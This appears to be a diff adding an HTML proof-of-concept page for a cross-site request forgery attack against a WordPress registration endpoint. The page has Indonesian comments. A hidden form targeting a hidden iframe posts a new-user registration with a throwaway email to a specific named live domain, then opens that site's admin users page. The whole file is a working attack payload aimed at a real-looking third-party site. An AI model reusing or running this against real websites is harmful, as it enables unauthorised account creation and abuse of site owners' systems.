@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CSRF Test - Hidden Iframe Method</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            padding: 20px;
+            background: #f0f0f0;
+        }
+        .container {
+            background: white;
+            padding: 20px;
+            border-radius: 10px;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.1);
+        }
+        button {
+            background: #ff6b6b;
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            font-size: 18px;
+            border-radius: 25px;
+            cursor: pointer;
+            margin: 10px;
+        }
+        .status {
+            padding: 15px;
+            background: #e9ecef;
+            border-radius: 5px;
+            margin: 15px 0;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🔴 CSRF Test - Hidden Iframe</h1>
+        
+        <div class="status" id="status">
+            🟢 Ready to test CSRF...
+        </div>
+
+        <!-- 🎯 INI IFRAME HIDDENNYA -->
+        <iframe name="hiddenIframe" style="display:none;" id="hiddenIframe"></iframe>
+
+        <!-- 🎯 INI FORM CSRF NYA -->
+        <form id="csrfForm" action="https://rumahtamushofia.my.id/wp-login.php?action=register" method="POST" target="hiddenIframe">
+            <input type="hidden" name="user_login" value="hidden_iframe_test">
+            <input type="hidden" name="user_email" value="skqzyiltvpbllkivti@enotj.com">
+            <input type="hidden" name="wp-submit" value="Register">
+        </form>
+
+        <button onclick="executeCSRF()">
+            🚀 Execute CSRF via Hidden Iframe
+        </button>
+
+        <button onclick="checkWordPress()">
+            📋 Check WordPress Users
+        </button>
+    </div>
+
+    <script>
+        function executeCSRF() {
+            const status = document.getElementById('status');
+            status.innerHTML = "🚀 Submitting CSRF form via hidden iframe...";
+            
+            // Submit form ke hidden iframe
+            document.getElementById('csrfForm').submit();
+            
+            // Tunggu sebentar, lalu check result
+            setTimeout(() => {
+                status.innerHTML = "✅ CSRF submitted!<br>";
+                status.innerHTML += "📝 Check WordPress admin for user: <strong>hidden_iframe_test</strong>";
+                
+                // Auto-buka WordPress admin setelah 2 detik
+                setTimeout(() => {
+                    window.open('https://rumahtamushofia.my.id/wp-admin/users.php', '_blank');
+                }, 2000);
+            }, 1000);
+        }
+
+        function checkWordPress() {
+            window.open('https://rumahtamushofia.my.id/wp-admin/users.php', '_blank');
+        }
+
+        console.log("🔴 Hidden Iframe CSRF Ready");
+        console.log("🔴 Iframe: ", document.getElementById('hiddenIframe'));
+    </script>
+</body>
+</html>
